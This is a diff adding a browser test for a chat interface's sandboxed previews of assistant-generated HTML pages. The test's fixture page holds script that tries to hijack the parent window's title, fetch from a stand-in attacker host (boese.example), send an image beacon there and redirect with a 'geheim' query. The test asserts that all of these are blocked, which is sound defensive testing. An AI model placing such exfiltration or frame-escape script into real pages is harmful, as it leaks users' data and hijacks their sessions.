@@ -84,3 +84,36 @@ test("previews: one card per file the chat made, a picture's formats together, l
     assert.deepEqual(errors, [])
   } finally { srv.close(); await b.close(); fs.rmSync(tmp, { recursive: true, force: true }) }
 })
+
+test("a page the chat made: small without its scripts, large it calculates – and reaches neither the window nor the network", async (t) => {
+  if (!where || !fs.existsSync(CHROME)) return t.skip("no browser")
+  const pw = await import(where), { start } = await import("../tools/themes/server.mjs")
+  const go = (f, re) => fs.readFileSync(at("../setup/" + f), "utf8").match(re)[1]
+  const chatPolicy = go("chat_frontend.go", /"Content-Security-Policy", "([^"]+)"/), pagePolicy = go("chat_vorschau.go", /"Content-Security-Policy", "([^"]*sandbox allow-scripts)"/)
+  for (const b of [await pw.chromium.launch({ executablePath: CHROME }), await pw.webkit.launch().catch(() => null)].filter(Boolean)) {
+    const srv = await start(at("../setup/ui")), out = []
+    try {
+      srv.set({ files: { [D + "kredit.html"]: { art: "seite" } }, messages: [{ id: "msg_1", type: "user", text: "Erklär das.", time: { created: 1 } },
+        { id: "msg_2", type: "assistant", content: [{ type: "text", text: `Fertig: [kredit.html](${D}kredit.html)` }], time: { created: 1, completed: 2 } }] })
+      const page = await b.newPage({ viewport: { width: 900, height: 900 } })
+      await page.route("https://boese.example/**", (r) => { out.push(r.request().url()); return r.fulfill({ body: "x" }) })
+      await page.route("**/__brain/chat?*", async (r) => { const a = await r.fetch(); await r.fulfill({ response: a, headers: { ...a.headers(), "content-security-policy": chatPolicy } }) })
+      await page.route("**/__brain/datei?*", (r) => r.fulfill({ contentType: "text/html; charset=utf-8", headers: { "content-security-policy": pagePolicy }, body:
+        `<h1 id=h>vorher</h1><script>document.getElementById("h").textContent = "gerechnet " + 6 * 7
+         try { parent.document.title = "gekapert" } catch (e) {} try { fetch("https://boese.example/f") } catch (e) {}
+         new Image().src = "https://boese.example/b"; setTimeout(() => { location.href = "https://boese.example/weg?geheim" }, 1000)</script>` }))
+      await page.goto(`http://127.0.0.1:${srv.port}/__brain/chat?session=ses_custom`)
+      await page.waitForSelector(".vs-mini")
+      await page.waitForTimeout(400)
+      const text = async (sel) => { const f = await (await page.$(sel)).contentFrame(); return f.textContent("#h", { timeout: 2000 }) }
+      assert.equal(await text(".vs-mini"), "vorher")
+      await page.click(".vs-view")
+      await page.waitForSelector(".vs-seite")
+      const f = await (await page.$(".vs-seite")).contentFrame()
+      await f.waitForFunction(() => document.getElementById("h").textContent === "gerechnet 42", null, { timeout: 900, polling: 20 })
+      await page.waitForTimeout(1500)
+      assert.deepEqual(out, [], "nothing leaves the device")
+      assert.notEqual(await page.title(), "gekapert")
+    } finally { srv.close(); await b.close() }
+  }
+})
